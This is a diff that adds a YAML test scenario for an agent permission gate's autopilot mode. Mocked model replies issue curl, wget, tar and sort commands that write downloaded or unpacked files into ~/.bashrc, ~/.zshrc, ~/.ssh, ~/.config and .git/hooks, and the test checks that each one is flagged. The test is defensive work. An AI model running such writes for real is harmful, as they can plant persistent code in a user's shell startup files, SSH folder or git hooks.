@@ -1195,3 +1195,96 @@ scenarios:
         eventually: { within: 20s, every: 200ms }
         expect:
           equal: { $.exists: true }
+
+  - id: al-103-more-ways-to-write-a-settings-file
+    name: "under --autopilot a write into a settings folder of the home folder or a git hook asks also when curl, wget, tar or sort does the writing, with every spelling of the option that names the place, while a download, an unpacked archive or a sorted file in the project or a temporary folder runs, and so does packing a settings folder"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al103-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al103-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al103-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al103-${run.id}/home/.config/tool/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al103-${run.id}/proj/list", "b\na\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; false && curl -fsSL -o ~/.config/tool/a https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; false && curl https://x.invalid/a --output ~/.bashrc || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; false && curl -sSLo\"$HOME/.zshrc\" https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; false && curl --output-dir ~/.config/tool -O https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; false && curl --output-dir ~ -o .profile https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; false && curl -o a https://x.invalid/a -o .git/hooks/pre-commit https://x.invalid/b || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; false && curl -o ~/.ssh/$X https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; false && wget -qO ~/.config/tool/a https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; false && wget --output-document=\"$HOME/.zshrc\" https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; false && wget -P ~/.config/tool https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-11; false && wget -P ~ https://x.invalid/dot/.bashrc || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-12; false && tar -xzf a.tgz -C ~/.config || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-13; false && tar xzf a.tgz -C .git/hooks || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-14; false && tar xfC a.tgz ~/.config || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-15; false && tar --extract --file=a.tgz --directory \"$HOME/.ssh\" || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-16; false && tar -xf a.tar -C ~ .zshrc || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-17; false && curl -s https://x.invalid/a | tar -xz -C ~/.config || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-18; false && sort -u -o ~/.zsh_history ~/.zsh_history || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-19; false && sort list --output=.git/hooks/pre-commit || true" } } }, { tool_use: { name: bash, input: { command: "touch asked-20; false && env LC_ALL=C sort -uo ~/.config/tool/a list || true" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "false && curl -fsSL -o vendor/a.js https://x.invalid/a.js || true" } } }, { tool_use: { name: bash, input: { command: "false && curl -o /tmp/a.tgz https://x.invalid/a.tgz || true" } } }, { tool_use: { name: bash, input: { command: "false && curl -sS -H 'X-o: ~/.config' --output-dir build -O https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && curl -s https://x.invalid/a -o \"$OUT\" || true" } } }, { tool_use: { name: bash, input: { command: "false && curl -s -K ~/.config/curlrc https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -qO- https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -O vendor/a https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -P vendor https://x.invalid/.a || true" } } }, { tool_use: { name: bash, input: { command: "false && tar -czf all.tgz -C ~/.config tool || true" } } }, { tool_use: { name: bash, input: { command: "false && tar tzf a.tgz -C ~/.config || true" } } }, { tool_use: { name: bash, input: { command: "false && tar -xzf a.tgz -C vendor --strip-components=1 || true" } } }, { tool_use: { name: bash, input: { command: "false && tar xzf a.tgz -C /tmp || true" } } }, { tool_use: { name: bash, input: { command: "sort -o list list && test \"$(head -1 list)\" = a" } } }, { tool_use: { name: bash, input: { command: "sort ~/.config/tool/a > sorted" } } }, { tool_use: { name: bash, input: { command: "tar -cf all.tar -C ~/.config tool && mkdir out && tar -xf all.tar -C out && test -e out/tool/a" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al103-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.bashrc"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.profile"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it may write to a settings file in your home folder, whose name Zest can't read: ~/.ssh/$X"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool"]
+            "$.entries[1].body.messages[2].content[10].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.bashrc"]
+            "$.entries[1].body.messages[2].content[11].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[12].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks"]
+            "$.entries[1].body.messages[2].content[13].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[14].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.ssh"]
+            "$.entries[1].body.messages[2].content[15].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[16].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[17].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zsh_history"]
+            "$.entries[1].body.messages[2].content[18].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[19].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[20].is_error"
+            - "$.entries[1].body.messages[2].content[21].is_error"
+            - "$.entries[1].body.messages[2].content[22].is_error"
+            - "$.entries[1].body.messages[2].content[23].is_error"
+            - "$.entries[1].body.messages[2].content[24].is_error"
+            - "$.entries[1].body.messages[2].content[25].is_error"
+            - "$.entries[1].body.messages[2].content[26].is_error"
+            - "$.entries[1].body.messages[2].content[27].is_error"
+            - "$.entries[1].body.messages[2].content[28].is_error"
+            - "$.entries[1].body.messages[2].content[29].is_error"
+            - "$.entries[1].body.messages[2].content[30].is_error"
+            - "$.entries[1].body.messages[2].content[31].is_error"
+            - "$.entries[1].body.messages[2].content[32].is_error"
+            - "$.entries[1].body.messages[2].content[33].is_error"
+            - "$.entries[1].body.messages[2].content[34].is_error"
+            - "$.entries[1].body.messages[2].content[35].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al103-${run.id}/home/.config/tool/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
